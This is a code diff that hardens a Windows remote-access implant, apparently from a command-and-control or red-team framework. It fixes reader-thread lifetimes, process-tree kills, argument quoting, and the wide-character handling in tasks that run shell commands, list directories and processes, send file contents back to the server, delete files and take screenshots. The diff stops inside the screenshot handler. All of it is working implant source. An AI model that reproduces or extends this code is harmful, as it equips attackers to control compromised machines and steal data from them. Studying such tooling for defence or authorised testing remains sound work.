@@ -80,13 +80,21 @@ static void result_fail(task_result *r, const char *fmt, ...)
 /* process runner                                                     */
 /* ------------------------------------------------------------------ */
 
-/* One reader-thread argument: drains a pipe read-end into a strbuf until
- * EOF (run_captured's capture plumbing; dotnet.c's inline hosting has its
- * own stop-event-driven reader because its pipes are process-lifetime). */
+/*
+ * One reader-thread argument: drains a pipe read-end into a HEAP strbuf
+ * until EOF. The thread's lifetime owns the argument AND the output
+ * buffer: a timed-out join used to leave the thread reading dead stack
+ * (the caller's strbuf and the arg both lived on run_captured's frame).
+ * On join timeout the capture is orphaned (orphan = 1) and the thread
+ * reclaims everything itself on exit - the caller only ever copies out
+ * what it joined.
+ */
 typedef struct {
     HANDLE  h_read;
-    strbuf *sb;
+    strbuf *sb;              /* heap strbuf owned by this arg */
     int     truncated;
+    int     orphan;          /* 1: thread reclaims on exit */
+    volatile LONG lock;      /* guards sb/truncated against the snapshot */
 } pipe_reader_arg;
 
 static DWORD WINAPI pipe_reader_thread(LPVOID param)
@@ -99,6 +107,10 @@ static DWORD WINAPI pipe_reader_thread(LPVOID param)
         if (!api.ReadFile(arg->h_read, buf, sizeof(buf), &got, NULL) || got == 0) {
             break;
         }
+        /* Lock: a timed-out join snapshots the capture concurrently. */
+        while (InterlockedCompareExchange(&arg->lock, 1, 0) != 0) {
+            api.Sleep(0);
+        }
         if (arg->sb->len < IMPLANT_MAX_OUTPUT) {
             size_t room = IMPLANT_MAX_OUTPUT - arg->sb->len;
             size_t take = got < room ? got : room;
@@ -109,8 +121,58 @@ static DWORD WINAPI pipe_reader_thread(LPVOID param)
         } else {
             arg->truncated = 1;
         }
+        InterlockedExchange(&arg->lock, 0);
+    }
+    if (arg->orphan) {
+        /* Outlived the caller: reclaim the capture (the handle too -
+         * nothing else references it once the slot is orphaned). */
+        api.CloseHandle(arg->h_read);
+        sb_free(arg->sb);
+        xfree(arg->sb);
+        xfree(arg);
     }
     return 0;
+}
+
+/*
+ * Joins one reader thread and folds its capture into *dest. On join
+ * timeout the thread is orphaned (it reclaims its own capture on exit);
+ * the bytes captured so far are snapshotted under the capture lock so a
+ * timeout still reports partial output. Returns 1 when the caller owns
+ * arg->sb/arg (the thread exited or never ran), 0 when the orphaned
+ * thread does.
+ */
+static int pipe_reader_join(HANDLE t, pipe_reader_arg *arg, strbuf *dest)
+{
+    if (t) {
+        if (api.WaitForSingleObject(t, 5000) == WAIT_OBJECT_0) {
+            api.CloseHandle(t);
+        } else {
+            /* Orphan: snapshot under the capture lock, then hand the
+             * capture over to the thread's exit path. */
+            while (InterlockedCompareExchange(&arg->lock, 1, 0) != 0) {
+                api.Sleep(0);
+            }
+            if (arg->sb->len) {
+                sb_append(dest, arg->sb->data, arg->sb->len);
+            }
+            if (arg->truncated) {
+                sb_appendf(dest, "\n...[truncated]");
+            }
+            InterlockedExchange(&arg->lock, 0);
+            arg->orphan = 1;
+            api.CloseHandle(t);
+            return 0;
+        }
+    }
+    /* Thread exited (or never existed): the capture is complete. */
+    if (arg->sb->len) {
+        sb_append(dest, arg->sb->data, arg->sb->len);
+    }
+    if (arg->truncated) {
+        sb_appendf(dest, "\n...[truncated]");
+    }
+    return 1;
 }
 
 /*
@@ -127,6 +189,11 @@ int run_captured(const char *command_line, const char *app_name,
     status->exit_code = -1;
     status->timed_out = 0;
     status->spawn_error = 0;
+    /* OOM upstream can hand a NULL command line (sb_appendf failure);
+     * strlen used to walk it. An empty line spawns the app alone. */
+    if (!command_line) {
+        command_line = "";
+    }
 
     HANDLE out_read = NULL, out_write = NULL, err_read = NULL, err_write = NULL;
     SECURITY_ATTRIBUTES sa;
@@ -155,45 +222,124 @@ int run_captured(const char *command_line, const char *app_name,
     si.hStdError = err_write;
     si.hStdInput = api.GetStdHandle(STD_INPUT_HANDLE);
 
-    char cmdline_buf[4096];
-    if (strlen(command_line) >= sizeof(cmdline_buf)) {
+    /* The command line is heap-sized to the API's real cap (the old 4 KiB
+     * stack buffer rejected long shell/PowerShell commands that
+     * CreateProcessA accepts fine). */
+    size_t cmdlen = strlen(command_line);
+    if (cmdlen >= IMPLANT_MAX_CMDLINE) {
         api.CloseHandle(out_read); api.CloseHandle(out_write);
         api.CloseHandle(err_read); api.CloseHandle(err_write);
         status->spawn_error = ERROR_BAD_ARGUMENTS;
         return -1;
     }
-    strcpy(cmdline_buf, command_line);
+    char *cmdline_buf = (char *)xmalloc(cmdlen + 1);
+    if (!cmdline_buf) {
+        api.CloseHandle(out_read); api.CloseHandle(out_write);
+        api.CloseHandle(err_read); api.CloseHandle(err_write);
+        status->spawn_error = ERROR_OUTOFMEMORY;
+        return -1;
+    }
+    memcpy(cmdline_buf, command_line, cmdlen + 1);
+
+    /* Job Object for the tree kill: a timeout used to TerminateProcess
+     * the DIRECT child only - grandchildren survived, kept the pipe write
+     * ends open and fed the reader-thread lifetime bug. With
+     * KILL_ON_JOB_CLOSE, closing the job takes the whole tree down and
+     * the pipes close deterministically. Assignment can fail on hosts
+     * where the process is already in a job (pre-Win8 nesting rules):
+     * the direct-child kill remains as the fallback. */
+    HANDLE job = NULL;
+    if (api.CreateJobObjectA && api.SetInformationJobObject &&
+        api.AssignProcessToJobObject) {
+        HANDLE j = api.CreateJobObjectA(NULL, NULL);
+        if (j) {
+            JOBOBJECT_EXTENDED_LIMIT_INFORMATION eli;
+            memset(&eli, 0, sizeof(eli));
+            eli.BasicLimitInformation.LimitFlags =
+                JOB_OBJECT_LIMIT_KILL_ON_JOB_CLOSE;
+            if (api.SetInformationJobObject(j,
+                                            JobObjectExtendedLimitInformation,
+                                            &eli, sizeof(eli))) {
+                job = j; /* assigned below, right after CreateProcess */
+            } else {
+                api.CloseHandle(j);
+            }
+        }
+    }
 
     BOOL ok = api.CreateProcessA(app_name, cmdline_buf, NULL, NULL, TRUE,
                              0, NULL, NULL, &si, &pi);
+    xfree(cmdline_buf);
+    if (ok && job) {
+        if (!api.AssignProcessToJobObject(job, pi.hProcess)) {
+            /* Assignment failed (e.g. pre-Win8 nesting rules): the job
+             * would kill nothing, so fall back to the direct kill. */
+            api.CloseHandle(job);
+            job = NULL;
+        }
+    }
     api.CloseHandle(out_write);
     api.CloseHandle(err_write);
     if (!ok) {
         api.CloseHandle(out_read);
         api.CloseHandle(err_read);
+        if (job) api.CloseHandle(job);
         status->spawn_error = api.GetLastError();
         return -1;
     }
 
-    pipe_reader_arg out_arg = {out_read, stdout_sb, 0};
-    pipe_reader_arg err_arg = {err_read, stderr_sb, 0};
-    HANDLE t_out = api.CreateThread(NULL, 0, pipe_reader_thread, &out_arg, 0, NULL);
-    HANDLE t_err = api.CreateThread(NULL, 0, pipe_reader_thread, &err_arg, 0, NULL);
+    /* Reader captures are heap-owned (thread lifetime), not stack. */
+    strbuf *out_cap = xmalloc(sizeof(*out_cap));
+    strbuf *err_cap = xmalloc(sizeof(*err_cap));
+    pipe_reader_arg *out_arg = xmalloc(sizeof(*out_arg));
+    pipe_reader_arg *err_arg = xmalloc(sizeof(*err_arg));
+    if (!out_cap || !err_cap || !out_arg || !err_arg) {
+        /* xfree(NULL) is a no-op; the zeroed strbufs hold no buffer. */
+        xfree(out_cap);
+        xfree(err_cap);
+        xfree(out_arg);
+        xfree(err_arg);
+        api.TerminateProcess(pi.hProcess, 1);
+        if (job) {
+            api.CloseHandle(job); /* kill-on-close takes the tree */
+        } else {
+            api.WaitForSingleObject(pi.hProcess, 5000);
+        }
+        api.CloseHandle(pi.hProcess);
+        api.CloseHandle(pi.hThread);
+        api.CloseHandle(out_read);
+        api.CloseHandle(err_read);
+        status->spawn_error = ERROR_OUTOFMEMORY;
+        return -1;
+    }
+    sb_init(out_cap);
+    sb_init(err_cap);
+    *out_arg = (pipe_reader_arg){out_read, out_cap, 0, 0, 0};
+    *err_arg = (pipe_reader_arg){err_read, err_cap, 0, 0, 0};
+    HANDLE t_out = api.CreateThread(NULL, 0, pipe_reader_thread, out_arg, 0, NULL);
+    HANDLE t_err = api.CreateThread(NULL, 0, pipe_reader_thread, err_arg, 0, NULL);
 
     DWORD wait = api.WaitForSingleObject(pi.hProcess, IMPLANT_TASK_TIMEOUT);
     if (wait == WAIT_TIMEOUT) {
-        api.TerminateProcess(pi.hProcess, 1);
-        api.WaitForSingleObject(pi.hProcess, 5000);
         status->timed_out = 1;
+        if (job) {
+            api.CloseHandle(job); /* KILL_ON_JOB_CLOSE: whole tree down */
+            job = NULL;
+        } else {
+            api.TerminateProcess(pi.hProcess, 1);
+        }
+        api.WaitForSingleObject(pi.hProcess, 5000);
+    } else if (job) {
+        api.CloseHandle(job); /* process exited: nothing left to kill */
+        job = NULL;
     }
 
-    /* Threads finish once the pipes close (process exit does that). */
-    if (t_out) api.WaitForSingleObject(t_out, 5000);
-    if (t_err) api.WaitForSingleObject(t_err, 5000);
-    if (t_out) api.CloseHandle(t_out);
-    if (t_err) api.CloseHandle(t_err);
-    api.CloseHandle(out_read);
-    api.CloseHandle(err_read);
+    /* Join the readers: with the tree dead the pipes close and they exit
+     * on their own. A lagging thread is orphaned - it reclaims its own
+     * capture (including the pipe read handle) - and the partial output
+     * is snapshotted into the caller's buffers either way. */
+    int out_owned = pipe_reader_join(t_out, out_arg, stdout_sb);
+    int err_owned = pipe_reader_join(t_err, err_arg, stderr_sb);
 
     DWORD code = 0;
     if (api.GetExitCodeProcess(pi.hProcess, &code) && code != STILL_ACTIVE) {
@@ -202,11 +348,19 @@ int run_captured(const char *command_line, const char *app_name,
     api.CloseHandle(pi.hProcess);
     api.CloseHandle(pi.hThread);
 
-    if (out_arg.truncated) {
-        sb_appendf(stdout_sb, "\n...[truncated]");
+    /* Only the OWNER closes the read handles: an orphaned reader already
+     * closed its own (a second CloseHandle could hit a recycled value). */
+    if (out_owned) {
+        api.CloseHandle(out_read);
+        sb_free(out_arg->sb);
+        xfree(out_arg->sb);
+        xfree(out_arg);
     }
-    if (err_arg.truncated) {
-        sb_appendf(stderr_sb, "\n...[truncated]");
+    if (err_owned) {
+        api.CloseHandle(err_read);
+        sb_free(err_arg->sb);
+        xfree(err_arg->sb);
+        xfree(err_arg);
     }
 
     /* Decode OEM output for cmd.exe / powershell. */
@@ -288,9 +442,14 @@ static void do_shell_like(const wire_task *task, size_t count,
     }
 }
 
-/* Appends one properly quoted argument to a command line (Windows rules).
- * Exported via tasks.h (dotnet.c's subproc mode builds its command line
- * with it). */
+/* Appends one properly quoted argument to a command line (Windows rules:
+ * a 2k-backslash run before a quote emits k backslashes and escapes the
+ * quote; a 2k+1 run emits k backslashes and a LITERAL quote; backslash
+ * runs anywhere else - including trailing, before the closing quote -
+ * are doubled). The old loop consumed the run but tested the run's FIRST
+ * character, so any backslash-before-quote fell into the raw-emit branch
+ * and the quote leaked unescaped, splitting the argument. Exported via
+ * tasks.h (dotnet.c's subproc mode builds its command line with it). */
 void append_quoted_arg(strbuf *cmdline, const char *arg)
 {
     sb_append(cmdline, " \"", 2);
@@ -300,27 +459,37 @@ void append_quoted_arg(strbuf *cmdline, const char *arg)
         while (p[back] == '\\') {
             back++;
         }
-        if (*p == '"') {
-            /* Double the backslash run, then emit an escaped quote. */
+        if (p[back] == '"') {
+            /* k backslashes before a quote: emit 2k+1 backslashes +
+             * the quote. The child's parser reads an odd run of 2n+1
+             * backslashes before a quote as n literal backslashes + a
+             * LITERAL quote (the quoted region stays open), so 2k+1
+             * yields exactly k backslashes + the quote - the uniform
+             * rule for every run length (k=0 is the classic \"). */
             for (size_t i = 0; i < back; i++) {
-                sb_append(cmdline, "\\\\", 2);
+                sb_append(cmdline, "\\\\", 2); /* two backslashes */
             }
-            sb_append(cmdline, "\\\"", 2);
-            p++;
-        } else if (back > 0 && p[back] == '\0') {
-            /* Trailing backslashes must be doubled before the closing quote. */
-            for (size_t i = 0; i < back; i++) {
-                sb_append(cmdline, "\\\\", 2);
+            sb_append(cmdline, "\\\"", 2); /* +1 backslash, then " */
+            p += back + 1;
+            continue;
+        }
+        if (back) {
+            /* Literal run (not before a quote): emit as-is. A TRAILING
+             * run is doubled - the closing quote must not swallow it
+             * (2k backslashes before the closing quote read back as k
+             * literals). */
+            if (p[back] == '\0') {
+                for (size_t i = 0; i < back; i++) {
+                    sb_append(cmdline, "\\\\", 2);
+                }
+            } else {
+                sb_append(cmdline, p, back);
             }
             p += back;
-        } else {
-            sb_append(cmdline, p, back);
-            p += back;
+            continue;
         }
-        if (*p) {
-            sb_append(cmdline, p, 1);
-            p++;
-        }
+        sb_append(cmdline, p, 1);
+        p++;
     }
     sb_append(cmdline, "\"", 1);
 }
@@ -333,9 +502,13 @@ static void do_exec(const wire_task *task, size_t count, task_result *out)
         return;
     }
 
-    /* Build a quoted command line from the args list. */
+    /* Build a quoted command line: the executable path FIRST (argv[0] -
+     * programs that inspect argv[0] must see it, exactly like spawn;
+     * lpApplicationName alone does not put it on the command line),
+     * then the args list. */
     strbuf cmdline;
     sb_init(&cmdline);
+    append_quoted_arg(&cmdline, path);
     const wire_str *args_list = wire_args_list(task, count);
     for (size_t ai = 0; ai < count; ai++)
         append_quoted_arg(&cmdline, args_list[ai].data ? args_list[ai].data : "");
@@ -441,9 +614,15 @@ static void do_cd(const wire_task *task, size_t count, task_result *out)
                         (unsigned long)api.GetLastError());
         } else {
             char cwd[MAX_PATH];
-            api.GetCurrentDirectoryA(sizeof(cwd), cwd);
-            out->exit_code = 0;
-            out->stdout_str = xstrdup(cwd);
+            /* Check the return: on failure cwd is uninitialized and
+             * xstrdup would scan past the stack buffer for a NUL. */
+            if (api.GetCurrentDirectoryA(sizeof(cwd), cwd)) {
+                out->exit_code = 0;
+                out->stdout_str = xstrdup(cwd);
+            } else {
+                result_fail(out, "GetCurrentDirectory failed (error %lu)",
+                            (unsigned long)api.GetLastError());
+            }
         }
         xfree(full);
         return;
@@ -458,6 +637,36 @@ static void do_cd(const wire_task *task, size_t count, task_result *out)
     }
 }
 
+/* Wide -> UTF-8 (xmalloc'd, NULL on failure). */
+static char *wide_to_utf8(const wchar_t *wide)
+{
+    int n = api.WideCharToMultiByte(CP_UTF8, 0, wide, -1, NULL, 0, NULL, NULL);
+    if (n <= 0) {
+        return NULL;
+    }
+    char *out = xmalloc((size_t)n);
+    if (!out) {
+        return NULL;
+    }
+    if (api.WideCharToMultiByte(CP_UTF8, 0, wide, -1, out, n, NULL, NULL) == 0) {
+        xfree(out);
+        return NULL;
+    }
+    return out;
+}
+
+/* Entry cap shared by dir and enum_dir (a large folder must not produce
+ * a multi-megabyte result that is later clipped or exhausts memory). */
+#define ENUM_DIR_MAX_ENTRIES 4096
+
+/*
+ * dir: human-readable listing. Resolved and enumerated in WIDE (the ANSI
+ * pass garbled non-ASCII names through the codepage, and its pattern
+ * builder indexed the ORIGINAL path with the RESOLVED path's length -
+ * for a relative path the resolved form (cwd + \ + path) is LONGER than
+ * the input, so the check read past the wire string). Entry count is
+ * capped like enum_dir's, with a truncation marker.
+ */
 static void do_dir(const wire_task *task, size_t count, task_result *out)
 {
     const char *path = wire_arg_path(task, count);
@@ -465,53 +674,92 @@ static void do_dir(const wire_task *task, size_t count, task_result *out)
         result_fail(out, "missing 'path' argument");
         return;
     }
-    char *resolved = resolve_session_path(path);
 
-    /* Ensure a trailing separator so patterns match contents. */
-    char pattern[1024];
-    size_t plen = strlen(resolved);
-    if (plen >= sizeof(pattern) - 2) {
-        xfree(resolved);
-        result_fail(out, "path too long");
+    wchar_t wcwd[MAX_PATH];
+    if (!api.GetCurrentDirectoryW(sizeof(wcwd) / sizeof(wcwd[0]), wcwd)) {
+        wcwd[0] = L'\0'; /* relative paths then resolve against "" */
+    }
+    size_t clen = 0; /* manual scan: no wcslen CRT shim to pull in */
+    if (wcwd[0]) {
+        while (wcwd[clen]) {
+            clen++;
+        }
+    }
+    size_t plen = strlen(path); /* UTF-8 bytes: worst case 1 wchar each */
+    wchar_t *wp = (wchar_t *)xmalloc((clen + plen + 4) * sizeof(wchar_t));
+    if (!wp) {
+        result_fail(out, "out of memory");
         return;
     }
-    strcpy(pattern, resolved);
-    xfree(resolved);
-    if (plen > 0 && path[plen - 1] != '\\' && path[plen - 1] != '/') {
-        /* Append the wildcard suffix directly: strcat would pull in libc at
-         * -Os (the PIC blob links -nostdlib), and plen bounds the buffer
-         * (checked above: plen <= sizeof(pattern) - 3, so +2 + NUL fits). */
-        pattern[plen++] = '\\';
+    int absolute = path[0] == '\\' || path[0] == '/' ||
+                   (path[1] == ':' &&
+                    (path[2] == '\\' || path[2] == '/' || path[2] == '\0'));
+    size_t o = 0;
+    if (!absolute) {
+        for (size_t i = 0; i < clen; i++) {
+            wp[o++] = wcwd[i];
+        }
+        wp[o++] = L'\\';
     }
-    pattern[plen++] = '*';
-    pattern[plen] = '\0';
+    int wpn = api.MultiByteToWideChar(CP_UTF8, 0, path, -1, wp + o,
+                                      (int)(plen + 2));
+    if (wpn <= 0) {
+        xfree(wp);
+        result_fail(out, "path is not valid UTF-8 (error %lu)",
+                    (unsigned long)api.GetLastError());
+        return;
+    }
+    o += (size_t)wpn - 1; /* the NUL MultiByteToWideChar wrote */
+    /* Ensure a trailing separator so the pattern matches contents. */
+    if (o == 0 || (wp[o - 1] != L'\\' && wp[o - 1] != L'/')) {
+        wp[o++] = L'\\';
+    }
+    wp[o++] = L'*';
+    wp[o] = L'\0';
 
     strbuf sb;
     sb_init(&sb);
     sb_appendf(&sb, "%-40s %12s  %-19s  %s\n", "Name", "Size", "Modified", "Attrs");
 
-    WIN32_FIND_DATAA fd;
-    HANDLE h = api.FindFirstFileA(pattern, &fd);
+    WIN32_FIND_DATAW fd;
+    HANDLE h = api.FindFirstFileW(wp, &fd);
     if (h == INVALID_HANDLE_VALUE) {
         result_fail(out, "FindFirstFile failed (error %lu)",
                     (unsigned long)api.GetLastError());
         sb_free(&sb);
+        xfree(wp);
         return;
     }
+    xfree(wp);
+    int listed = 0;
+    int truncated = 0;
     do {
+        if (listed >= ENUM_DIR_MAX_ENTRIES) {
+            truncated = 1;
+            break;
+        }
+        char *name = wide_to_utf8(fd.cFileName);
+        if (!name) {
+            continue; /* unconvertible name: skip the row */
+        }
         char mtime[32];
         filetime_to_string(&fd.ftLastWriteTime, mtime, sizeof(mtime));
         if (fd.dwFileAttributes & FILE_ATTRIBUTE_DIRECTORY) {
-            sb_appendf(&sb, "%-40s %12s  %-19s  %s\n", fd.cFileName,
+            sb_appendf(&sb, "%-40s %12s  %-19s  %s\n", name,
                        "<DIR>", mtime, attr_name(fd.dwFileAttributes));
         } else {
             unsigned long long size =
                 ((unsigned long long)fd.nFileSizeHigh << 32) | fd.nFileSizeLow;
-            sb_appendf(&sb, "%-40s %12llu  %-19s  %s\n", fd.cFileName, size,
+            sb_appendf(&sb, "%-40s %12llu  %-19s  %s\n", name, size,
                        mtime, attr_name(fd.dwFileAttributes));
         }
-    } while (api.FindNextFileA(h, &fd));
+        xfree(name);
+        listed++;
+    } while (api.FindNextFileW(h, &fd));
     api.FindClose(h);
+    if (truncated) {
+        sb_appendf(&sb, "...[%d+ more entries truncated]\n", listed);
+    }
 
     out->exit_code = 0;
     out->stdout_str = sb.data ? sb.data : xstrdup("");
@@ -533,8 +781,9 @@ static void do_dir(const wire_task *task, size_t count, task_result *out)
  * Explorer order the browser shows). An empty/missing path lists the
  * session working directory; the resolved absolute path always comes back
  * in "path" so the client can name the root it never knew about.
+ * (ENUM_DIR_MAX_ENTRIES / wide_to_utf8 live above do_dir: both listings
+ * share them.)
  */
-#define ENUM_DIR_MAX_ENTRIES 4096
 
 typedef struct {
     int is_dir;
@@ -543,23 +792,6 @@ typedef struct {
     char modified[24];
     char attrs[8];
 } enum_entry;
-
-static char *wide_to_utf8(const wchar_t *wide)
-{
-    int n = api.WideCharToMultiByte(CP_UTF8, 0, wide, -1, NULL, 0, NULL, NULL);
-    if (n <= 0) {
-        return NULL;
-    }
-    char *out = xmalloc((size_t)n);
-    if (!out) {
-        return NULL;
-    }
-    if (api.WideCharToMultiByte(CP_UTF8, 0, wide, -1, out, n, NULL, NULL) == 0) {
-        xfree(out);
-        return NULL;
-    }
-    return out;
-}
 
 /* Fallback for enum_entry_cmp when the msvcrt _stricmp slot is unresolved
  * (the CRT shim is optional on stripped hosts): case-folded byte compare,
@@ -628,10 +860,18 @@ static int sb_lit(strbuf *sb, const char *s)
 static void do_enum_dir(const wire_task *task, size_t count, task_result *out)
 {
     const char *path = wire_arg_path(task, count);
-    char base[MAX_PATH + 8]; /* always UTF-8 from here on */
+    /* base is heap-sized from the ACTUAL resolved path (UTF-8 from here
+     * on): the old fixed MAX_PATH+8 buffer silently truncated longer
+     * paths, so a long or multibyte cwd listed the wrong directory. */
+    strbuf base;
+    sb_init(&base);
     if (path && *path) {
         char *resolved = resolve_session_path(path);
-        snprintf(base, sizeof(base), "%s", resolved);
+        if (!resolved) {
+            result_fail(out, "out of memory");
+            return;
+        }
+        sb_append(&base, resolved, strlen(resolved));
         xfree(resolved);
     } else {
         wchar_t wcwd[MAX_PATH];
@@ -640,36 +880,66 @@ static void do_enum_dir(const wire_task *task, size_t count, task_result *out)
                         (unsigned long)api.GetLastError());
             return;
         }
-        int n = api.WideCharToMultiByte(CP_UTF8, 0, wcwd, -1, base,
-                                    sizeof(base), NULL, NULL);
+        int n = api.WideCharToMultiByte(CP_UTF8, 0, wcwd, -1, NULL, 0,
+                                        NULL, NULL);
         if (n <= 0) {
             result_fail(out, "WideCharToMultiByte failed (error %lu)",
                         (unsigned long)api.GetLastError());
             return;
         }
+        char *u = (char *)xmalloc((size_t)n);
+        if (!u ||
+            api.WideCharToMultiByte(CP_UTF8, 0, wcwd, -1, u, n, NULL,
+                                    NULL) <= 0) {
+            xfree(u);
+            result_fail(out, "WideCharToMultiByte failed (error %lu)",
+                        (unsigned long)api.GetLastError());
+            return;
+        }
+        sb_append(&base, u, (size_t)n - 1); /* the NUL is not content */
+        xfree(u);
     }
 
-    /* Wildcard over the folder's contents (trailing separator optional). */
-    char pattern[MAX_PATH + 16];
-    size_t plen = strlen(base);
-    if (plen == 0) {
-        strcpy(pattern, "*");
-    } else if (base[plen - 1] == '\\' || base[plen - 1] == '/') {
-        snprintf(pattern, sizeof(pattern), "%s*", base);
-    } else {
-        snprintf(pattern, sizeof(pattern), "%s\\*", base);
+    /* Wildcard over the folder's contents (trailing separator optional).
+     * Heap-sized like base: the fixed buffers truncated long paths. */
+    size_t plen = base.len;
+    char *pattern = (char *)xmalloc(plen + 4);
+    if (!pattern) {
+        sb_free(&base);
+        result_fail(out, "out of memory");
+        return;
     }
-    wchar_t wpattern[MAX_PATH + 16];
-    if (api.MultiByteToWideChar(CP_UTF8, 0, pattern, -1, wpattern,
-                            sizeof(wpattern) / sizeof(wpattern[0])) == 0) {
+    if (plen) {
+        memcpy(pattern, base.data, plen);
+    }
+    size_t po = plen;
+    if (plen == 0) {
+        pattern[po++] = '*';
+    } else if (pattern[plen - 1] == '\\' || pattern[plen - 1] == '/') {
+        pattern[po++] = '*';
+    } else {
+        pattern[po++] = '\\';
+        pattern[po++] = '*';
+    }
+    pattern[po] = '\0';
+    wchar_t *wpattern = (wchar_t *)xmalloc((po + 2) * sizeof(wchar_t));
+    if (!wpattern ||
+        api.MultiByteToWideChar(CP_UTF8, 0, pattern, -1, wpattern,
+                                (int)(po + 2)) == 0) {
+        xfree(pattern);
+        xfree(wpattern);
+        sb_free(&base);
         result_fail(out, "MultiByteToWideChar failed (error %lu)",
                     (unsigned long)api.GetLastError());
         return;
     }
+    xfree(pattern);
 
     enum_entry *entries =
         xcalloc(ENUM_DIR_MAX_ENTRIES, sizeof(*entries));
     if (!entries) {
+        xfree(wpattern);
+        sb_free(&base);
         result_fail(out, "out of memory");
         return;
     }
@@ -679,6 +949,8 @@ static void do_enum_dir(const wire_task *task, size_t count, task_result *out)
     HANDLE h = api.FindFirstFileW(wpattern, &fd);
     if (h == INVALID_HANDLE_VALUE) {
         xfree(entries);
+        xfree(wpattern);
+        sb_free(&base);
         result_fail(out, "FindFirstFileW failed (error %lu)",
                     (unsigned long)api.GetLastError());
         return;
@@ -718,7 +990,9 @@ static void do_enum_dir(const wire_task *task, size_t count, task_result *out)
     sb_init(&sb);
     int oom = 0;
     oom |= sb_lit(&sb, "{\"path\":");
-    oom |= json_puts_sb(&sb, base);
+    oom |= json_puts_sb(&sb, base.data ? base.data : "");
+    xfree(wpattern);
+    sb_free(&base);
     oom |= sb_lit(&sb, ",\"entries\":[");
     for (int i = 0; i < found; i++) {
         if (i > 0) {
@@ -773,7 +1047,31 @@ static void do_type(const wire_task *task, size_t count, task_result *out)
         content[len] = '\0';
     }
     out->exit_code = 0;
-    out->stdout_str = content; /* raw passthrough */
+    /* Raw-binary-safe: stdout serializes via strlen, so everything past
+     * the first embedded NUL used to be LOST for binary files despite
+     * the raw-passthrough expectation. NUL-free content keeps the console
+     * passthrough; binary content rides as RES_DATA + a file name (the
+     * BOF-exfil channel - the server stores result payloads). */
+    if (!memchr(content, '\0', len)) {
+        out->stdout_str = content;
+        return;
+    }
+    out->data = content;
+    out->data_len = len;
+    char note[96];
+    pic_snprintf(note, sizeof(note), "%lu bytes (binary payload)\n",
+                 (unsigned long)len);
+    out->stdout_str = xstrdup(note);
+    /* Name the payload after the file's base name. */
+    const char *base = path;
+    for (const char *p = path; *p; p++) {
+        if (*p == '\\' || *p == '/') {
+            base = p + 1;
+        }
+    }
+    if (*base) {
+        out->file_name = xstrdup(base);
+    }
 }
 
 static void do_download(const wire_task *task, size_t count, task_result *out)
@@ -1120,9 +1418,12 @@ static void do_ps(const wire_task *task, size_t count, task_result *out)
         sb_free(&sb);
         return;
     }
-    PROCESSENTRY32 pe;
+    /* W enumeration: the A variant garbles non-ASCII process names
+     * through the ANSI codepage; names are converted to UTF-8 for the
+     * wire (the client splits rows on '\t'). */
+    PROCESSENTRY32W pe;
     pe.dwSize = sizeof(pe);
-    if (api.Process32First(snap, &pe)) {
+    if (api.Process32FirstW(snap, &pe)) {
         do {
             DWORD sess = 0;
             api.ProcessIdToSessionId(pe.th32ProcessID, &sess);
@@ -1149,12 +1450,14 @@ static void do_ps(const wire_task *task, size_t count, task_result *out)
                 process_bits_name(hProc, bits, sizeof(bits));
                 api.CloseHandle(hProc);
             }
+            char *name = wide_to_utf8(pe.szExeFile);
             sb_appendf(&sb, "%lu\t%lu\t%lu\t%s\t%s\t%s\t%s\t%s\t%s\n",
                        (unsigned long)pe.th32ProcessID,
                        (unsigned long)pe.th32ParentProcessID,
                        (unsigned long)sess, user, integrity, container,
-                       protection, bits, pe.szExeFile);
-        } while (api.Process32Next(snap, &pe));
+                       protection, bits, name ? name : "?");
+            xfree(name);
+        } while (api.Process32NextW(snap, &pe));
     } else {
         sb_appendf(&sb, "(snapshot empty: error %lu)",
                    (unsigned long)api.GetLastError());
@@ -1562,14 +1865,18 @@ static void do_del(const wire_task *task, size_t count, task_result *out)
         result_fail(out, "cannot resolve '%s'", path);
         return;
     }
-    /* Clear hidden/read-only first; ignore failure (the delete below
-     * reports the real error if it matters). */
+    /* Clear hidden/read-only first; a FAILED delete restores them (the
+     * file should not be left attribute-mutated just because the delete
+     * did not land). */
     DWORD attrs = api.GetFileAttributesA(resolved);
+    int cleared = 0;
     if (attrs != INVALID_FILE_ATTRIBUTES &&
         (attrs & (FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_READONLY))) {
-        api.SetFileAttributesA(resolved,
-                               attrs & ~(FILE_ATTRIBUTE_HIDDEN |
-                                         FILE_ATTRIBUTE_READONLY));
+        if (api.SetFileAttributesA(resolved,
+                                   attrs & ~(FILE_ATTRIBUTE_HIDDEN |
+                                             FILE_ATTRIBUTE_READONLY))) {
+            cleared = 1;
+        }
     }
     BOOL ok = api.DeleteFileA(resolved);
     DWORD err = ok ? 0 : api.GetLastError();
@@ -1577,6 +1884,9 @@ static void do_del(const wire_task *task, size_t count, task_result *out)
         /* Likely a directory: try the directory-only path. */
         ok = api.RemoveDirectoryA(resolved);
         err = ok ? 0 : api.GetLastError();
+    }
+    if (!ok && cleared) {
+        api.SetFileAttributesA(resolved, attrs); /* roll back */
     }
     if (!ok) {
         char msg[256];
@@ -2626,32 +2936,46 @@ static void do_screenshot(const wire_task *task, size_t count, task_result *out)
     ep.Parameter[0].Value = &quality;
 
     if (blt_ok && p_bitmap(bmp, NULL, &image) == 0) {
-        char temp_dir[MAX_PATH] = "";
-        if (api.GetTempPathA(sizeof(temp_dir), temp_dir)) {
-            char tmp[MAX_PATH];
-            if (api.GetTempFileNameA(temp_dir, "gde", 0, tmp)) {
-                wchar_t tmp_w[MAX_PATH];
-                api.MultiByteToWideChar(CP_UTF8, 0, tmp, -1, tmp_w, MAX_PATH);
-                /* PNG ignores encoder params; JPEG takes the quality one. */
-                if (p_save(image, tmp_w, encoder, png ? NULL : &ep) == 0) {
-                    size_t len = 0;
-                    char *blob = read_whole_file(tmp, &len);
-                    if (blob && len > 0 && len <= IMPLANT_MAX_FILE) {
-                        out->data = blob;         /* raw PNG/JPEG bytes */
-                        out->data_len = len;
-                        out->exit_code = 0;
-                        char summary[128];
-                        snprintf(summary, sizeof(summary),
-                                  "%dx%d %s, %lu bytes", width, height,
-                                  png ? "png" : "jpeg", (unsigned long)len);
-                        summary[sizeof(summary) - 1] = '\0';
-                        out->stdout_str = xstrdup(summary);
-                    } else {
-                        xfree(blob);
-                    }
+        /* ONE canonical WIDE temp name: GDI+ saves through it, and the
+         * read-back/delete use its CP_ACP rendering. The old A pair +
+         * a CP_UTF8 conversion mixed codepages, so on a non-ASCII temp
+         * path the save went to a different (replacement-char) name
+         * than the read/delete - capture failed and left a stray file. */
+        wchar_t temp_dir[MAX_PATH] = L"";
+        wchar_t tmp_w[MAX_PATH] = L"";
